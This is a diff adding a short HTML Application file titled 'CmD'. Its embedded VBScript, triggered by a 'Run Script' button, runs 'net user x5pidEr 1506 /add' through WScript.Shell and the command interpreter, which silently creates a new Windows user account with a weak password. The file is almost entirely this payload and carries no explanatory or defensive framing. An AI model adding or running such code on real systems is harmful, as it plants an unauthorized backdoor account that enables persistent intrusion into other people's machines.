@@ -1,0 +1,21 @@
+<head>
+<title>CmD</title>
+<HTA:APPLICATION 
+     APPLICATIONNAME="%CmD%"
+     SCROLL="YES"
+     SINGLEINSTANCE="yes"
+     WINDOWSTATE="maximize"
+>
+</head>
+ 
+<script language="VBScript">
+  Sub CmD
+        SET objSHeLL=CreateObject("WScript.Shell")
+        objSHeLL.Run("%COMSPEC% /C net user x5pidEr 1506 /add")
+    End Sub
+</script>
+ 
+<body>
+<input type="button" value="Run Script" name="run_button"  onClick="CmD"><p> 
+ 
+</body>
